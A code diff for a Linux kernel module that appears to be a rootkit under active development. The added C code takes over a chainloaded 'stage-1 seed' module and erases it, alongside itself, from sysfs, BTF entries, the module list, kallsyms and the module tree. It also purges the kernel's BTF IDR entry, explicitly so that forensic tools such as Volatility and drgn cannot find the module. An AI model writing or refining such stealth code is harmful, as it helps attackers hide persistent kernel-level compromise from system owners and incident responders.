@@ -25,7 +25,7 @@ static void module_hide_deferred_work(struct work_struct *work)
     module_hide_current();
 }  /* deferred work: module hide only */
 
-static void __remove_btf_sysfs(struct module *mod)
+static void __remove_btf_sysfs(struct module *mod, bool capture_id)
 {
     /* v8.6 (MP-2): kernel/bpf/btf.c registers /sys/kernel/btf/<modname>
      * at MODULE_STATE_COMING and never removes it (we never unload) —
@@ -34,7 +34,9 @@ static void __remove_btf_sysfs(struct module *mod)
      * btf *btf; bin_attribute *sysfs_attr; int flags; }. Walk the static
      * btf_modules list, match our module, remove the bin file.
      * v8.9 (F7): also capture btf->id via btf_obj_id() so bpf_hook.c
-     * can filter BPF_BTF_GET_NEXT_ID / BPF_BTF_GET_FD_BY_ID. */
+     * can filter BPF_BTF_GET_NEXT_ID / BPF_BTF_GET_FD_BY_ID.
+     * capture_id=false is used for the adopted stage-1 seed: purge its
+     * IDR entry without overwriting the stage-2 id bpf_hook filters. */
     static struct list_head *(*btf_modules_fn)(void) = NULL;
     static struct kobject *(*btf_kobj_fn)(void) = NULL;
     static u32 (*fn_btf_obj_id)(const struct btf *) = NULL;
@@ -72,9 +74,14 @@ static void __remove_btf_sysfs(struct module *mod)
         struct btf    **btp = (struct btf **)(bm + 24);
         struct bin_attribute **bap = (struct bin_attribute **)(bm + 32);
         if (*bmp == mod) {
+            u32 btf_id = 0;
+
             /* Capture BTF id before sysfs removal for F7 filtering */
-            if (fn_btf_obj_id && *btp)
-                WRITE_ONCE(nch_hidden_btf_id, fn_btf_obj_id(*btp));
+            if (fn_btf_obj_id && *btp) {
+                btf_id = fn_btf_obj_id(*btp);
+                if (capture_id)
+                    WRITE_ONCE(nch_hidden_btf_id, btf_id);
+            }
             /* F18: purge entry from btf_idr so Volatility/drgn walking
              * the kernel IDR directly no longer finds this module's BTF.
              * Hold btf_idr_lock (spinlock) across the removal as the
@@ -86,9 +93,9 @@ static void __remove_btf_sysfs(struct module *mod)
                 p_btf_idr = (struct idr *)resolve_sym("btf_idr");
             if (!p_btf_idr_lock)
                 p_btf_idr_lock = (spinlock_t *)resolve_sym("btf_idr_lock");
-            if (fn_idr_remove && p_btf_idr && nch_hidden_btf_id) {
+            if (fn_idr_remove && p_btf_idr && btf_id) {
                 if (p_btf_idr_lock) spin_lock_irqsave(p_btf_idr_lock, btf_idr_flags);
-                fn_idr_remove(p_btf_idr, nch_hidden_btf_id);
+                fn_idr_remove(p_btf_idr, btf_id);
                 if (p_btf_idr_lock) spin_unlock_irqrestore(p_btf_idr_lock, btf_idr_flags);
                 /* Do NOT btf_put() here: the btf object is still
                  * referenced by the btf_modules list entry (the kernel's
@@ -97,7 +104,8 @@ static void __remove_btf_sysfs(struct module *mod)
                  * leaves a dangling btf_mod->btf and a later btf_get()
                  * or an open sysfs read can dereference freed memory.
                  * Keep the object alive (a bounded leak) instead. */
-                WRITE_ONCE(nch_hidden_btf_id, 0);
+                if (capture_id && READ_ONCE(nch_hidden_btf_id) == btf_id)
+                    WRITE_ONCE(nch_hidden_btf_id, 0);
             }
             if (*bap)
                 sysfs_remove_bin_file(kobj, *bap);
@@ -175,6 +183,34 @@ static void __remove_symbols_from_kallsyms(struct module *mod)
 }
 
 
+/* Adopt the stage-1 seed module after chainload.  The seed exports its
+ * THIS_MODULE pointer via nch_seed_module_self; stage-2 resolves it before
+ * zeroing the seed's kallsyms, registers the seed's VA/physical ranges so
+ * every hiding/redaction hook covers it, then removes it from every module
+ * visibility surface (sysfs/BTF/module list/kallsyms/mod_tree). */
+static void __hide_foreign_seed(void)
+{
+    struct module *seed;
+    unsigned long *slot;
+
+    slot = (unsigned long *)resolve_sym("nch_seed_module_self");
+    if (!slot)
+        return;
+    seed = (struct module *)READ_ONCE(*(struct module **)slot);
+    if (!seed || seed == THIS_MODULE || !seed->name[0])
+        return;
+
+    sd_register_foreign_module(seed);
+    __remove_from_sysfs(seed);
+    __remove_btf_sysfs(seed, false);
+    __remove_from_module_list(seed);
+    __sanitize_module_info(seed);
+    __remove_symbols_from_kallsyms(seed);
+#ifndef MTREE_OFF
+    module_hide_mod_tree_for(seed);
+#endif
+}
+
 notrace void module_hide_current(void)
 {
     struct module *mod = THIS_MODULE;
@@ -190,7 +226,7 @@ notrace void module_hide_current(void)
     WRITE_ONCE(nch_mod_kobj, &mod->mkobj.kobj);
 
     __remove_from_sysfs(mod);
-    __remove_btf_sysfs(mod);   /* v8.6 (MP-2): before name sanitize */
+    __remove_btf_sysfs(mod, true);   /* v8.6 (MP-2): before name sanitize */
     __remove_from_module_list(mod);
 
     __sanitize_module_info(mod);
@@ -201,6 +237,7 @@ notrace void module_hide_current(void)
     module_hide_mod_tree();
 #endif
 
+    __hide_foreign_seed();
     hider_state.hidden = true;
 }
 
